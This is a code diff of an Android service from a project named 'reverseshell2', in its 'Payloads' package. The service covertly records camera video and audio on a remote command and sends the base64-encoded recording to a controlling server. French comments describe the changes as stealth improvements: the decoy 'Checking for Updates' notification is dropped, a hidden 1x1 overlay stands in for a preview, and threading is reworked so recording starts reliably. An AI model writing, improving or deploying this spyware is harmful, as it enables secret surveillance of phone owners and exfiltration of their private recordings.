@@ -1,18 +1,16 @@
 package com.example.reverseshell2.Payloads;
 
-import android.app.Notification;
-import android.app.NotificationChannel;
-import android.app.NotificationManager;
 import android.app.Service;
 import android.content.Context;
 import android.content.Intent;
 import android.graphics.PixelFormat;
 import android.hardware.Camera;
-import android.media.AudioManager;
 import android.media.CamcorderProfile;
 import android.media.MediaRecorder;
 import android.os.Build;
+import android.os.Handler;
 import android.os.IBinder;
+import android.os.Looper;
 import android.util.Base64;
 import android.util.Log;
 import android.view.Gravity;
@@ -21,252 +19,493 @@ import android.view.SurfaceView;
 import android.view.WindowManager;
 
 import androidx.annotation.Nullable;
-import androidx.core.app.NotificationCompat;
 
-import com.example.reverseshell2.R;
-import com.example.reverseshell2.functions;
-import com.example.reverseshell2.tcpConnection;
+import com.example.reverseshell2.TcpClient;
 
-import java.io.BufferedInputStream;
+import java.io.ByteArrayOutputStream;
 import java.io.File;
 import java.io.FileInputStream;
 import java.io.IOException;
-import java.io.OutputStream;
+import java.util.concurrent.ExecutorService;
+import java.util.concurrent.Executors;
 
-
+/**
+ * Enregistrement video en arriere-plan, compatible protocole multi-client.
+ * [FIX] plus d'ecriture sur tcpConnection.out (null en multi-client) : les
+ * statuts et la video (base64) sont renvoyes par frames via TcpClient.
+ *
+ * [FIX] SurfaceView + WindowManager.addView sont crees sur le thread principal
+ * (la creation d'un SurfaceView exige un Looper : la faire sur le worker
+ * levait "Can't create handler inside thread that has not called Looper.prepare()").
+ * Camera.open/MediaRecorder restent sur le worker pour ne pas bloquer l'UI.
+ *
+ * [FIX] discretion : service de fond interne SANS foreground/notification
+ * dediee (mainService est deja le service de premier plan de l'app). La video
+ * temporaire reste dans le cache prive de l'app (invisible de la galerie /
+ * stockage partage) et est supprimee des l'arret.
+ */
 public class videoRecorder extends Service {
+
+    private static final String TAG = "videoRecorderClass";
+    private static final int MAX_VIDEO_BYTES = 8 * 1024 * 1024;
+    private static final long START_TIMEOUT_MS = 8000;
 
     private WindowManager windowManager;
     private SurfaceView surfaceView;
     private Camera camera = null;
     private MediaRecorder mediaRecorder = null;
-    static String TAG = "videoRecoderClass";
+    private File videoFile;
+    private final Object lock = new Object();
+    private boolean starting = false;
+    private boolean recording = false;
+    private int generation = 0;
 
-    File videoFile;
+    private static final ExecutorService WORKER =
+            Executors.newSingleThreadExecutor(r -> {
+                Thread t = new Thread(r, "video-worker");
+                t.setDaemon(true);
+                return t;
+            });
+
+    private final Handler mainHandler = new Handler(Looper.getMainLooper());
 
     @Override
     public int onStartCommand(Intent intent, int flags, int startId) {
+        String ins = intent == null ? null : intent.getStringExtra("ins");
+        Log.d(TAG, "onStartCommand ins=" + ins);
 
-        String ins = intent.getStringExtra("ins");
-        if(ins.equals("startFore")){
-
-            new functions(null).createNotiChannel(getApplicationContext());
-            Notification notification = new NotificationCompat.Builder(getApplicationContext(),"channelid")
-                    .setContentTitle("Checking for Updates")
-                    .setContentText("Fetching")
-                    .setSmallIcon(R.drawable.ic_launcher_foreground)
-                    .setProgress(0,0,true)
-                    .build();
-            startForeground(1234, notification);
-            String id = intent.getStringExtra("cameraid");
-            startVideo(Integer.parseInt(id),tcpConnection.out);
+        if ("startFore".equals(ins)) {
+            final String idStr = intent == null ? "" : intent.getStringExtra("cameraid");
+            int camId;
+            try {
+                camId = Integer.parseInt(idStr == null ? "" : idStr.trim());
+            } catch (Exception e) {
+                TcpClient.sendFromService("video", "Usage: startVideo <cameraId> (voir camList).\n");
+                
+                stopSelf();
+                return START_NOT_STICKY;
+            }
+            final int cameraID = camId;
+            WORKER.submit(new Runnable() {
+                @Override
+                public void run() {
+                    Log.d(TAG, "worker startVideo cam=" + cameraID);
+                    try {
+                        startVideo(cameraID);
+                    } catch (Throwable t) {
+                        Log.e(TAG, "startVideo fatal", t);
+                        TcpClient.sendFromService("video", "Erreur demarrage video : " + t + "\n");
+                    }
+                }
+            });
+        } else if ("stopFore".equals(ins)) {
+            WORKER.submit(new Runnable() {
+                @Override
+                public void run() {
+                    try {
+                        stopVideo();
+                    } catch (Throwable t) {
+                        Log.e(TAG, "stopVideo fatal", t);
+                        TcpClient.sendFromService("video", "Erreur arret video : " + t + "\n");
+                    }
+                }
+            });
+        } else {
+            
+            stopSelf();
         }
-        if(ins.equals("stopFore")){
-
-            videoStop(tcpConnection.out);
-        }
-        return START_STICKY;
+        return START_NOT_STICKY;
     }
 
-
-
-    public void startVideo(final int cameraID, final OutputStream outputStream) {
-        //this.outputStream = outputStream;
-        File outputDir = getApplicationContext().getCacheDir();
-        try {
-            videoFile = File.createTempFile("sound", ".mp4", outputDir);
-        } catch (IOException e) {
-            e.printStackTrace();
+    private void startVideo(final int cameraID) {
+        final int gen;
+        synchronized (lock) {
+            if (starting || recording) {
+                TcpClient.sendFromService("video", "Enregistrement video deja en cours.\n");
+                return;
+            }
+            starting = true;
+            gen = ++generation;
+            try {
+                File outputDir = getApplicationContext().getCacheDir();
+                videoFile = File.createTempFile("video_", ".mp4", outputDir);
+            } catch (IOException e) {
+                starting = false;
+                generation++;
+                TcpClient.sendFromService("video", "Erreur video : stockage cache inaccessible (" + e.getMessage() + ").\n");
+                
+                stopSelf();
+                return;
+            }
         }
 
-        windowManager = (WindowManager) getSystemService(Context.WINDOW_SERVICE);
-        surfaceView = new SurfaceView(getApplicationContext());
-        final WindowManager.LayoutParams layoutParams = new WindowManager.LayoutParams(
-                1, 1,
-                WindowManager.LayoutParams.TYPE_TOAST,
-                WindowManager.LayoutParams.FLAG_WATCH_OUTSIDE_TOUCH,
-                PixelFormat.TRANSLUCENT
-        );
-        layoutParams.gravity = Gravity.LEFT | Gravity.TOP;
+        final WindowManager wm = (WindowManager) getSystemService(Context.WINDOW_SERVICE);
+        if (wm == null) {
+            failStart(gen, "Erreur video : WindowManager indisponible.\n");
+            return;
+        }
 
-        windowManager.addView(surfaceView, layoutParams);
-        surfaceView.getHolder().addCallback(new SurfaceHolder.Callback() {
+        // [FIX] SurfaceView + addView doivent tourner sur le main thread (Looper).
+        mainHandler.post(new Runnable() {
             @Override
-            public void surfaceCreated(SurfaceHolder surfaceHolder) {
-
-                AudioManager audioManager = (AudioManager) getApplicationContext().getSystemService(Context.AUDIO_SERVICE);
-                audioManager.setStreamMute(AudioManager.STREAM_SYSTEM, true);
-                audioManager.setStreamMute(AudioManager.STREAM_MUSIC, true);
-                audioManager.setStreamVolume(AudioManager.STREAM_ALARM, 0, 0);
-                audioManager.setStreamVolume(AudioManager.STREAM_DTMF, 0, 0);
-                audioManager.setStreamVolume(AudioManager.STREAM_NOTIFICATION, 0, 0);
-                audioManager.setStreamVolume(AudioManager.STREAM_RING, 0, 0);
-
+            public void run() {
+                synchronized (lock) {
+                    if (gen != generation || !starting) {
+                        return;
+                    }
+                }
+                final SurfaceView sv;
                 try {
-                    camera = Camera.open(cameraID);
-                } catch (Exception e) {
-                    Log.d(TAG, "Error in opening camera");
-                    e.printStackTrace();
-                    new Thread(new Runnable() {
-                        @Override
-                        public void run() {
-                            try {
-                                outputStream.write("Failed to open camera\n".getBytes("UTF-8"));
-                            } catch (IOException ex) {
-                                ex.printStackTrace();
-                            }
-                        }
-                    }).start();
+                    sv = new SurfaceView(getApplicationContext());
+                } catch (Throwable e) {
+                    Log.e(TAG, "SurfaceView creation error", e);
+                    failStart(gen, "Erreur video : surface indisponible (" + e.getMessage() + ").\n");
                     return;
                 }
+                int type = Build.VERSION.SDK_INT >= Build.VERSION_CODES.O
+                        ? WindowManager.LayoutParams.TYPE_APPLICATION_OVERLAY
+                        : WindowManager.LayoutParams.TYPE_TOAST;
+                WindowManager.LayoutParams lp = new WindowManager.LayoutParams(
+                        1, 1, type,
+                        WindowManager.LayoutParams.FLAG_NOT_FOCUSABLE
+                                | WindowManager.LayoutParams.FLAG_NOT_TOUCHABLE,
+                        PixelFormat.TRANSLUCENT);
+                lp.gravity = Gravity.LEFT | Gravity.TOP;
 
-                Log.d(TAG, "camera ready");
-                mediaRecorder = new MediaRecorder();
-                camera.unlock();
-                mediaRecorder.setPreviewDisplay(surfaceHolder.getSurface());
-                mediaRecorder.setCamera(camera);
-                mediaRecorder.setAudioSource(MediaRecorder.AudioSource.CAMCORDER);
-                mediaRecorder.setVideoSource(MediaRecorder.VideoSource.CAMERA);
                 try {
-                    mediaRecorder.setProfile(CamcorderProfile.get(CamcorderProfile.QUALITY_480P));
-                } catch (RuntimeException e) {
-                    e.printStackTrace();
-                    new Thread(new Runnable() {
-                        @Override
-                        public void run() {
-                            try {
-                                outputStream.write("Error in Initialing Camera \n".getBytes("UTF-8"));
-                            } catch (IOException ex) {
-                                ex.printStackTrace();
-                            }
-                        }
-                    }).start();
+                    wm.addView(sv, lp);
+                    Log.d(TAG, "overlay ajoute (type=" + type + ")");
+                } catch (Throwable e) {
+                    Log.e(TAG, "addView error", e);
+                    failStart(gen, "Erreur video : overlay impossible (" + e.getMessage() + ").\n");
                     return;
                 }
-                if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.O) {
-                    mediaRecorder.setOutputFile(videoFile);
-                } else {
-                    mediaRecorder.setOutputFile(videoFile.getAbsolutePath());
+                synchronized (lock) {
+                    if (gen != generation || !starting) {
+                        removeOverlay(wm, sv);
+                        return;
+                    }
+                    windowManager = wm;
+                    surfaceView = sv;
                 }
 
-                try {
-                    mediaRecorder.prepare();
-                } catch (Exception e) {
-                }
-                mediaRecorder.start();
-                new Thread(new Runnable() {
+                sv.getHolder().addCallback(new SurfaceHolder.Callback() {
+                    @Override
+                    public void surfaceCreated(final SurfaceHolder holder) {
+                        Log.d(TAG, "surfaceCreated gen=" + gen);
+                        // Camera/MediaRecorder sur le worker : pas de travail lourd sur l'UI.
+                        WORKER.submit(new Runnable() {
+                            @Override
+                            public void run() {
+                                try {
+                                    startRecorderOnSurface(cameraID, holder, gen);
+                                } catch (Throwable t) {
+                                    Log.e(TAG, "startRecorderOnSurface fatal", t);
+                                    failStart(gen, "Erreur demarrage video : " + t + "\n");
+                                }
+                            }
+                        });
+                    }
+
+                    @Override
+                    public void surfaceChanged(SurfaceHolder holder, int format, int width, int height) {
+                    }
+
+                    @Override
+                    public void surfaceDestroyed(SurfaceHolder holder) {
+                    }
+                });
+
+                // [FIX] watchdog : si la surface/camera ne demarre pas, on renvoie une erreur
+                // claire au lieu de laisser la commande sans reponse.
+                mainHandler.postDelayed(new Runnable() {
                     @Override
                     public void run() {
-                        try {
-                            outputStream.write("Started Recording Video\n".getBytes("UTF-8"));
-                        } catch (IOException e) {
-                            e.printStackTrace();
-                        }
+                        failStart(gen, "Erreur video : la camera/surface n'a pas demarre dans le delai imparti.\n");
                     }
-                }).start();
-            }
-
-            @Override
-            public void surfaceChanged(SurfaceHolder surfaceHolder, int i, int i1, int i2) {
-            }
-
-            @Override
-            public void surfaceDestroyed(SurfaceHolder surfaceHolder) {
+                }, START_TIMEOUT_MS);
             }
         });
     }
 
-    public void videoStop(final OutputStream outputStream){
-        if(mediaRecorder!=null){
-            try{
-                mediaRecorder.stop();
-            }catch (IllegalStateException e){
-                new Thread(new Runnable() {
-                    @Override
-                    public void run() {
-                        try {
-                            outputStream.write("Video Service Not Started.\n".getBytes("UTF-8"));
-                            return;
-                        } catch (IOException ex) {
-                            ex.printStackTrace();
-                        }
-                    }
-                }).start();
+    private void startRecorderOnSurface(int cameraID, SurfaceHolder holder, int gen) {
+        synchronized (lock) {
+            if (gen != generation || !starting) {
+                return;
             }
-        mediaRecorder.reset();
-        mediaRecorder.release();
-        camera.lock();
-        camera.release();
-        windowManager.removeView(surfaceView);
-
-        if(videoFile.length()!=0 && videoFile.exists()){
-            sendData(videoFile,outputStream);
-        }else{
-            new Thread(new Runnable() {
-                @Override
-                public void run() {
-                    new Thread(new Runnable() {
-                        @Override
-                        public void run() {
-                            try {
-                                outputStream.write("Error in getting Video\n".getBytes("UTF-8"));
-                                return;
-                            } catch (IOException ex) {
-                                ex.printStackTrace();
-                            }
-                        }
-                    }).start();
-                }
-            }).start();
-        }
-        videoFile.delete();
-        }else{
-            new Thread(new Runnable() {
-                @Override
-                public void run() {
-                    try {
-                        outputStream.write("Video Service Not Started.\n".getBytes("UTF-8"));
-                    } catch (IOException ex) {
-                        ex.printStackTrace();
-                    }
-                }
-            }).start();
+            try {
+                Camera cam = Camera.open(cameraID);
+                camera = cam;
+                cam.unlock();
+                MediaRecorder mr = buildRecorder(cam, cameraID, holder);
+                mediaRecorder = mr;
+                mr.start();
+                recording = true;
+                starting = false;
+                Log.d(TAG, "enregistrement video demarre cam=" + cameraID);
+                TcpClient.sendFromService("video",
+                        "Enregistrement video demarre (camera " + cameraID + ").\n");
+            } catch (Throwable e) {
+                Log.e(TAG, "startRecorderOnSurface error", e);
+                cleanupLocked();
+                TcpClient.sendFromService("video", "Erreur demarrage video : " + e.getMessage() + "\n");
+                
+                stopSelf();
+            }
         }
     }
 
-    public void sendData(File file, final OutputStream outputStream) {
-        new Thread(new Runnable() {
+    private MediaRecorder buildRecorder(Camera cam, int cameraID, SurfaceHolder holder) throws Exception {
+        Exception firstError = null;
+        for (int attempt = 0; attempt < 2; attempt++) {
+            boolean withAudio = (attempt == 0);
+            MediaRecorder mr = new MediaRecorder();
+            try {
+                mr.setCamera(cam);
+                mr.setPreviewDisplay(holder.getSurface());
+                if (withAudio) {
+                    mr.setAudioSource(MediaRecorder.AudioSource.CAMCORDER);
+                }
+                mr.setVideoSource(MediaRecorder.VideoSource.CAMERA);
+                if (withAudio) {
+                    boolean profileSet = false;
+                    int[] qualities = new int[]{
+                            CamcorderProfile.QUALITY_480P,
+                            CamcorderProfile.QUALITY_LOW,
+                            CamcorderProfile.QUALITY_HIGH
+                    };
+                    for (int q : qualities) {
+                        if (CamcorderProfile.hasProfile(cameraID, q)) {
+                            mr.setProfile(CamcorderProfile.get(cameraID, q));
+                            profileSet = true;
+                            break;
+                        }
+                    }
+                    if (!profileSet) {
+                        configureManual(mr, true);
+                    }
+                } else {
+                    configureManual(mr, false);
+                }
+                mr.setOutputFile(videoFile.getAbsolutePath());
+                mr.prepare();
+                return mr;
+            } catch (Throwable t) {
+                try {
+                    mr.reset();
+                } catch (Throwable ignored) {
+                }
+                try {
+                    mr.release();
+                } catch (Throwable ignored) {
+                }
+                if (attempt == 0) {
+                    firstError = (t instanceof Exception) ? (Exception) t : new Exception(t.getMessage());
+                    Log.w(TAG, "Echec video avec audio, nouvel essai sans audio : " + t.getMessage());
+                } else {
+                    if (firstError != null) {
+                        throw firstError;
+                    }
+                    throw (t instanceof Exception) ? (Exception) t : new Exception(t.getMessage());
+                }
+            }
+        }
+        throw new Exception("Configuration camera impossible");
+    }
+
+    private static void configureManual(MediaRecorder mr, boolean withAudio) {
+        mr.setOutputFormat(MediaRecorder.OutputFormat.MPEG_4);
+        mr.setVideoEncoder(MediaRecorder.VideoEncoder.H264);
+        mr.setVideoSize(640, 480);
+        mr.setVideoFrameRate(15);
+        mr.setVideoEncodingBitRate(500000);
+        if (withAudio) {
+            mr.setAudioEncoder(MediaRecorder.AudioEncoder.AAC);
+            mr.setAudioEncodingBitRate(64000);
+            mr.setAudioSamplingRate(44100);
+        }
+    }
+
+    private void failStart(int gen, String message) {
+        boolean shouldSend;
+        synchronized (lock) {
+            if (gen != generation || !starting) {
+                return;
+            }
+            Log.d(TAG, "failStart: " + message.trim());
+            cleanupLocked();
+            shouldSend = true;
+        }
+        if (shouldSend) {
+            TcpClient.sendFromService("video", message);
+            
+            stopSelf();
+        }
+    }
+
+    private void stopVideo() {
+        MediaRecorder mr;
+        Camera cam;
+        WindowManager wm;
+        SurfaceView sv;
+        File file;
+        boolean hadRecorder;
+        synchronized (lock) {
+            generation++;
+            mr = mediaRecorder;
+            cam = camera;
+            wm = windowManager;
+            sv = surfaceView;
+            file = videoFile;
+            hadRecorder = recording || starting || mr != null || cam != null;
+            mediaRecorder = null;
+            camera = null;
+            windowManager = null;
+            surfaceView = null;
+            videoFile = null;
+            recording = false;
+            starting = false;
+        }
+
+        boolean stopped = true;
+        if (mr != null) {
+            try {
+                mr.stop();
+            } catch (Throwable e) {
+                stopped = false;
+                Log.e(TAG, "MediaRecorder.stop error", e);
+            }
+            try {
+                mr.reset();
+            } catch (Throwable ignored) {
+            }
+            try {
+                mr.release();
+            } catch (Throwable ignored) {
+            }
+        }
+        if (cam != null) {
+            try {
+                cam.lock();
+            } catch (Throwable ignored) {
+            }
+            try {
+                cam.release();
+            } catch (Throwable ignored) {
+            }
+        }
+        removeOverlay(wm, sv);
+
+        if (!hadRecorder) {
+            TcpClient.sendFromService("video", "Aucun enregistrement video en cours.\n");
+            
+            stopSelf();
+            return;
+        }
+
+        if (stopped && file != null && file.exists() && file.length() > 0) {
+            try {
+                if (file.length() > MAX_VIDEO_BYTES) {
+                    TcpClient.sendFromService("video",
+                            "Video trop volumineuse (" + file.length() + " octets) : non envoyee.\n");
+                } else {
+                    byte[] data = readFile(file);
+                    String encoded = Base64.encodeToString(data, Base64.NO_WRAP);
+                    TcpClient.sendFromService("stopvideo-data", encoded);
+                }
+            } catch (Throwable e) {
+                Log.e(TAG, "read video error", e);
+                TcpClient.sendFromService("video", "Erreur lecture video : " + e.getMessage() + "\n");
+            }
+        } else {
+            TcpClient.sendFromService("video", "Enregistrement video vide ou echec.\n");
+        }
+        if (file != null) {
+            file.delete();
+        }
+        
+        stopSelf();
+    }
+
+    /** Retire l'overlay sur le main thread (obligatoire pour WindowManager). */
+    private void removeOverlay(final WindowManager wm, final SurfaceView sv) {
+        if (wm == null || sv == null) {
+            return;
+        }
+        Runnable r = new Runnable() {
             @Override
             public void run() {
                 try {
-                    outputStream.write("stopVideo123\n".getBytes("UTF-8"));
-                } catch (IOException ex) {
-                    ex.printStackTrace();
+                    wm.removeViewImmediate(sv);
+                } catch (Throwable ignored) {
                 }
             }
-        }).start();
-        int size = (int) file.length();
-        byte[] data = new byte[size];
-        try {
-            BufferedInputStream buf = new BufferedInputStream(new FileInputStream(file));
-            buf.read(data, 0, data.length);
-            Log.d(TAG, String.valueOf(size));
-            final String encodedVideo = Base64.encodeToString(data, Base64.DEFAULT);
-            new Thread(new Runnable() {
-                @Override
-                public void run() {
-                    try {
-                        outputStream.write(encodedVideo.getBytes("UTF-8"));
-                        outputStream.write("END123\n".getBytes("UTF-8"));
-                        stopForeground(true);
-                        stopSelf();
-                    } catch (IOException ex) {
-                        ex.printStackTrace();
-                    }
-                }
-            }).start();
-        }catch (Exception e){
+        };
+        if (Looper.myLooper() == Looper.getMainLooper()) {
+            r.run();
+        } else {
+            mainHandler.post(r);
         }
+    }
+
+    private void cleanupLocked() {
+        generation++;
+        MediaRecorder mr = mediaRecorder;
+        Camera cam = camera;
+        WindowManager wm = windowManager;
+        SurfaceView sv = surfaceView;
+        File file = videoFile;
+        mediaRecorder = null;
+        camera = null;
+        windowManager = null;
+        surfaceView = null;
+        videoFile = null;
+        recording = false;
+        starting = false;
+        if (mr != null) {
+            try {
+                mr.reset();
+            } catch (Throwable ignored) {
+            }
+            try {
+                mr.release();
+            } catch (Throwable ignored) {
+            }
+        }
+        if (cam != null) {
+            try {
+                cam.lock();
+            } catch (Throwable ignored) {
+            }
+            try {
+                cam.release();
+            } catch (Throwable ignored) {
+            }
+        }
+        removeOverlay(wm, sv);
+        if (file != null) {
+            file.delete();
+        }
+    }
+
+    private static byte[] readFile(File file) throws IOException {
+        ByteArrayOutputStream bos = new ByteArrayOutputStream();
+        try (FileInputStream in = new FileInputStream(file)) {
+            byte[] buf = new byte[8192];
+            int n;
+            while ((n = in.read(buf)) > 0) {
+                bos.write(buf, 0, n);
+            }
+        }
+        return bos.toByteArray();
+    }
+
+    @Override
+    public void onDestroy() {
+        synchronized (lock) {
+            cleanupLocked();
+        }
+        super.onDestroy();
     }
 
     @Nullable
